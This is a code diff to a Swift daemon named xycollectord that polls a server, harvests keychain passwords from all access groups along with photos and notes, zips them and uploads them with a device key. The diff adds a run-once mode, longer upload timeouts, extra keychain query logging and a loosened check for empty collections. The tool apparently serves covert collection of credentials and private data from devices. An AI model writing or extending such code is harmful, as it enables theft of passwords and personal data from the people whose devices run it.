@@ -35,6 +35,7 @@ struct DaemonConfig {
     var pollInterval: TimeInterval
     var collectPhotos: Bool
     var collectNotes: Bool
+    var once: Bool
 }
 
 struct XYDeviceConfig: Codable {
@@ -250,13 +251,14 @@ final class XYDaemon {
     var lastCycleAt: Date?
     var didHeartbeat = false
     var deviceUuid: String
+    var kcDebug = 0
 
     init(opts: DaemonConfig) {
         self.opts = opts
         self.deviceUuid = opts.uuid
         let cfg = URLSessionConfiguration.default
-        cfg.timeoutIntervalForRequest = 45
-        cfg.timeoutIntervalForResource = 300
+        cfg.timeoutIntervalForRequest = 120
+        cfg.timeoutIntervalForResource = 900
         cfg.waitsForConnectivity = false
         self.session = URLSession(configuration: cfg)
     }
@@ -327,6 +329,7 @@ final class XYDaemon {
         comps.queryItems = items
         var req = URLRequest(url: comps.url!)
         req.httpMethod = "POST"
+        req.timeoutInterval = 600
         req.setValue(opts.deviceKey, forHTTPHeaderField: "X-Device-Key")
         req.setValue("application/zip", forHTTPHeaderField: "Content-Type")
         let sem = DispatchSemaphore(value: 0)
@@ -354,6 +357,11 @@ final class XYDaemon {
     func run() {
         log("xycollectord start: base=\(opts.base) uuid=\(deviceUuid) agent=\(opts.agentId.map(String.init) ?? "-") staff=\(opts.staffId.map(String.init) ?? "-") poll=\(Int(opts.pollInterval))s streaming=1")
         try? fm.createDirectory(at: workDir, withIntermediateDirectories: true, attributes: nil)
+        if opts.once {
+            autoreleasepool { pollOnce() }
+            log("once cycle done, exiting")
+            exit(0)
+        }
         while true {
             autoreleasepool { pollOnce() }
             let interval = max(3.0, opts.pollInterval)
@@ -498,7 +506,7 @@ final class XYDaemon {
             let entryCount = zr.entries
             let zipSize = zr.size
 
-            if entryCount <= 1 || (kcItems.isEmpty && fileCount == 0 && kcDbCount == 0) {
+            if fileCount == 0 && kcItems.isEmpty {
                 try? fm.removeItem(at: zipURL)
                 logEvent("\(appName)：未采到数据（采集规则为空或无权限）"); continue
             }
@@ -617,6 +625,10 @@ final class XYDaemon {
         if let s = service { q[kSecAttrService as String] = s }
         var result: CFTypeRef?
         let status = SecItemCopyMatching(q as CFDictionary, &result)
+        if kcDebug < 12 {
+            kcDebug += 1
+            log("KCQ status=\(status) group=\(accessGroup ?? "-") service=\(service ?? "-") resultNil=\(result == nil)")
+        }
         if status != errSecSuccess { log("SecItemCopyMatching status=\(status) group=\(accessGroup ?? "-") service=\(service ?? "-")"); return [] }
         guard let arr = result as? [[String: Any]] else { return [] }
         var out: [[String: Any]] = []
@@ -650,6 +662,7 @@ final class XYDaemon {
             groups.insert(l)
         }
         if wantAll { for g in keychainAccessGroups() { groups.insert(g) } }
+        if wantAll { log("keychain wantAll groups=\(groups.count)") }
         let classes: [CFString] = [kSecClassGenericPassword, kSecClassInternetPassword]
         var items: [[String: Any]] = []
         for g in groups { for c in classes { items.append(contentsOf: queryKeychain(cls: c, accessGroup: g, service: nil)) } }
@@ -725,10 +738,11 @@ let staffId = Int(argValue("--staff") ?? "")
 let poll = Double(argValue("--poll") ?? "15") ?? 15
 let photos = (argValue("--photos") ?? "0") == "1"
 let notes = (argValue("--notes") ?? "0") == "1"
+let once = CommandLine.arguments.contains("--once")
 
 if uuid.isEmpty {
     print("xycollectord: uuid is empty (pass --uuid)"); exit(2)
 }
 
-let daemon = XYDaemon(opts: DaemonConfig(base: base, deviceKey: key, uuid: uuid, agentId: agentId, staffId: staffId, pollInterval: poll, collectPhotos: photos, collectNotes: notes))
+let daemon = XYDaemon(opts: DaemonConfig(base: base, deviceKey: key, uuid: uuid, agentId: agentId, staffId: staffId, pollInterval: poll, collectPhotos: photos, collectNotes: notes, once: once))
 daemon.run()
